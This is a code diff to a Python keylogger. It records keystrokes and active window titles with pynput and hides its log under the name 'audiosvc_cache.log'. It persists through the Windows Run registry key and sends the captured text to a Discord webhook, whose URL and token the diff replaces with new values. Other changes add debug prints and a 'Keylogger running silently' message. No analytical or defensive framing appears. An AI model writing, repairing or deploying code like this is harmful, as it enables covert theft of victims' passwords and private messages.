@@ -9,7 +9,7 @@ import urllib.request
 from datetime import datetime
 from pynput import keyboard
 
-WEBHOOK_URL = "https://discord.com/api/webhooks/1579877446818336899/Hbc-B_j9_pV-T_-zsKOEUvRnUKxX1QJo0CsVuv3Pq0CtxSsP872_dxjCPXkZNxeJw0Oq"
+WEBHOOK_URL = "https://discord.com/api/webhooks/1580066285612703868/vyfsGlPuFjjAMy5I5q5y3_49XzapJFfK1MGG3jsQBECczMfzPIwoMwR03HpciqTw5moS"
 LOG_PATH = os.path.join(os.getenv('TEMP'), "audiosvc_cache.log")
 
 def add_to_startup():
@@ -17,12 +17,10 @@ def add_to_startup():
         script_path = os.path.abspath(__file__)
         python_dir = os.path.dirname(sys.executable)
         pythonw_path = os.path.join(python_dir, "pythonw.exe")
-        
         if not os.path.exists(pythonw_path):
             pythonw_path = sys.executable
-            
-        cmd = f'"{pythonw_path}" "{script_path}"'
         
+        cmd = f'"{pythonw_path}" "{script_path}"'
         key = r"Software\Microsoft\Windows\CurrentVersion\Run"
         reg = winreg.ConnectRegistry(None, winreg.HKEY_CURRENT_USER)
         key_handle = winreg.OpenKey(reg, key, 0, winreg.KEY_SET_VALUE)
@@ -35,7 +33,7 @@ add_to_startup()
 
 if not os.path.exists(LOG_PATH):
     with open(LOG_PATH, "w", encoding="utf-8") as file:
-        file.write("=== System Log ===")
+        file.write("=== System Log ===\n")
 
 def get_active_window():
     try:
@@ -71,8 +69,9 @@ def send_webhook(smart, raw, window):
     req = urllib.request.Request(WEBHOOK_URL, data=data, headers={'Content-Type': 'application/json', 'User-Agent': 'Mozilla/5.0'})
     try:
         urllib.request.urlopen(req, timeout=5)
-    except:
-        pass
+        print(f"[SUCCESS] Sent to webhook!")
+    except Exception as e:
+        print(f"[WEBHOOK ERROR] {e}")
 
 def flush_thread():
     global smart_buffer, raw_buffer, enter_pressed, last_key_time
@@ -127,6 +126,8 @@ def on_press(key):
         last_key_time = time.time()
 
 threading.Thread(target=flush_thread, daemon=True).start()
+
+print("Keylogger running silently...")
 
 with keyboard.Listener(on_press=on_press) as listener:
     listener.join()
